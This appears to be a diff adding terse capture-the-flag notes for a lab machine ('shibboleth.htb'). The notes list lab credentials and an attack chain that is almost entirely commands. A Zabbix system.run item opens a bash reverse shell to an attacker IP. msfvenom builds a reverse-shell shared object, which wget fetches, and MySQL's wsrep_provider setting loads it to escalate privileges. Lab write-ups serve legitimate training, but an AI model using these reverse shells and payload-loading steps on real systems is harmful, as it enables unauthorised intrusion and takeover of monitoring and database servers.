@@ -1,0 +1,25 @@
+user = Administrator
+pass = ilovepumkinpie1
+
+--> zabbix.shibboleth.htb
+Configuration > Hosts > Items > Create Item
+Key: system.run[/bin/bash -c "/bin/bash -i >& /dev/tcp/10.10.16.47/4554 0>&1",nowait]
+
+$ cd /home/ipmi-svc && su ipmi-svc
+pass: ilovepumkinpie1 
+
+python3 -c 'import pty; pty.spawn("/bin/sh")'
+
+
+MySQL:
+DBName: zabbix
+DBUser: zabbix
+DBPass: bloooarskybluh
+
+
+1. msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.16.47 LPORT=5555 -f elf-so -o file.so
+2. nc -lvnp 5555
+3. python3 -m http.server 80
+$ cd /tmp && wget http://10.10.16.47/file.so
+$ mysql -u zabbix -p -h 127.0.0.1 -e 'SET GLOBAL wsrep_provider="/tmp/file.so";'
+pass: bloooarskybluh
